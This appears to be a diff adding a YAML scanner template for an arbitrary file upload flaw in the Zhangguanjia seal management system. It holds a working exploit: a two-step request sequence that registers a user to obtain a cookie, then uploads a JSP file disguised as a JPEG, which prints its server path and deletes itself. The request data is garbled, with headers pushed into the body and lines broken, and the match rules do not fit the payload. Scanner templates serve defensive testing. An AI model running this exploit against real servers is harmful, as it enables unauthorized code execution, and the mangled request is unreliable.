@@ -1,0 +1,137 @@
+Id:
+VulnIde: 'vuln-Tss-7012'
+Name: '章管家印章管理系统任意文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/seal/sealApply/uploadFileByChunks.htm?token=dingtalk_token&person_id=402881858e973787018f9570ffc7064e&chunk=1&chunks=1&guid=1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0)
+    PostData: |-
+      Gecko/20100101 Firefox/128.0
+      Accept:text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/pn
+      g,image/svg+xml,*/*;q=0.8
+      Accept-Encoding: gzip, deflate
+      Accept-Language:
+      zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Cookie: sid=58139d92-115f-4e9b-99a1-ee200a8b17a0;
+      ZHANGIN_CHECKBOX=false;
+      ZHANGIN_MOBILE=;JSESSIONID=30A3F3F324080E3B327FEB2EB82E2CB0
+      Content-Type: multipart/form-data;
+      boundary=---------------------------207841546620877116262865515242
+      Content-Length: 140
+      -----------------------------207841546620877116262865515242
+      Content-Disposition: form-data; name=""file""; filename=""1.jsp""
+      Content-Type: image/jpeg
+      <%@ page import= ""java.io.File"" %>
+      <%
+      out.println("" 111"");
+      String filePath = application.getRealPath(request.getServletPath());
+      out.println(filePath);
+      new File(filePath).delete();
+      %>
+      -----------------------------207841546620877116262865515242--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】章管家印章管理系统任意文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E章管家印章管理系统任意文件上传漏洞%3C/p%3E
+  %3Cp%3E第一步：先要新建用户获取 cookie%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /api/personSeal_jdy/saveUser.htm HTTP/1.1
+  Host: hostname
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:128.0) Gecko/20100101
+  Firefox/128.0
+  Accept: image/avif,image/webp,image/png,image/svg+xml,image/*;q=0.8,*/*;q=0.5
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate, br
+  Cookie: sid=f12633bf-86df-4054-ae1e-4434c6c1f9f9; ZHANGIN_CHECKBOX=false;"
+  " ZHANGIN_MOBILE=
+   Priority: u=4, i
+   Content-Type: application/json
+   Content-Length: 213
+   {""op"" :{},""data"" :{""mobile"" :"" 13333333333"",""uid"" :"" 13333333333"",""password"" :"" 123456"",""name"" :""t
+   estuser"",""return_url"":""https://www.baidu.com"",""apisecretkey"":""1"",""_id"":""1"",""mail_address"":""11
+   1@qq.com""},""b7o4ntosbfp"" :""=""}
+  %3C/pre%3E
+  %3Cp%3E第二步 通过刚才的用户登陆获取 Cookie 文件上传%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /seal/sealApply/uploadFileByChunks.htm?token=dingtalk_token&person_id=402881858e973787018f9570ffc7064e&chunk=1&chunks=1&guid=1 HTTP/1.1
+  Host:hostname
+  User-Agent: Mozilla/5.0 (Windows NT 10.0;
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-18155）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=118155
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 章管家印章管理系统任意文件上传漏洞
+    Description: |
+      【语料描述】章管家印章管理系统任意文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E章管家印章管理系统任意文件上传漏洞%3C/p%3E
+      %3Cp%3E第一步：先要新建用户获取 cookie%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /api/personSeal_jdy/saveUser.htm HTTP/1.1
+      Host: hostname
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:128.0) Gecko/20100101
+      Firefox/128.0
+      Accept: image/avif,image/webp,image/png,image/svg+xml,image/*;q=0.8,*/*;q=0.5
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate, br
+      Cookie: sid=f12633bf-86df-4054-ae1e-4434c6c1f9f9; ZHANGIN_CHECKBOX=false;"
+      " ZHANGIN_MOBILE=
+       Priority: u=4, i
+       Content-Type: application/json
+       Content-Length: 213
+       {""op"" :{},""data"" :{""mobile"" :"" 13333333333"",""uid"" :"" 13333333333"",""password"" :"" 123456"",""name"" :""t
+       estuser"",""return_url"":""https://www.baidu.com"",""apisecretkey"":""1"",""_id"":""1"",""mail_address"":""11
+       1@qq.com""},""b7o4ntosbfp"" :""=""}
+      %3C/pre%3E
+      %3Cp%3E第二步 通过刚才的用户登陆获取 Cookie 文件上传%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /seal/sealApply/uploadFileByChunks.htm?token=dingtalk_token&person_id=402881858e973787018f9570ffc7064e&chunk=1&chunks=1&guid=1 HTTP/1.1
+      Host:hostname
+      User-Agent: Mozilla/5.0 (Windows NT 10.0;
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-18155）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-18155)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-18155). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
